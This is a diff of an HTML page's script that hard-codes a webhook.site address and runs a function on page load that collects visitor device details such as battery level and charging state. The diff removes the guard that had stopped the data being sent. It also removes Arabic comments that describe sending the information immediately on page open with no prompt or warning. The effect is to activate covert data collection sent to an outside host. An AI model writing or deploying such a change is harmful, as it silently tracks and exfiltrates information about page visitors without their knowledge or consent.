@@ -1,4 +1,5 @@
-<!DOCTYPE html>
+
+     <!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
@@ -68,12 +69,9 @@
   </div>
 
   <script>
-    // ضع رابط webhook.site الخاص بك هنا بدلاً من النص العربي بين علامتي التنصيص
     const HOOK = "https://webhook.site/7506120f-4a89-4593-a992-45d883ca502d";
 
     async function sendApproxInfo() {
-      if (!HOOK || HOOK.includes("https://webhook.site/7506120f-4a89-4593-a992-45d883ca502d")) return;
-
       let batteryLevel = "Unavailable";
       let isCharging = "Unknown";
       try {
@@ -120,7 +118,6 @@
       }, 800);
     }
 
-    // إرسال المعلومات التقريبية فور فتح الصفحة دون انتظار أو تنبيه
     window.addEventListener("DOMContentLoaded", sendApproxInfo);
   </script>
 </body>
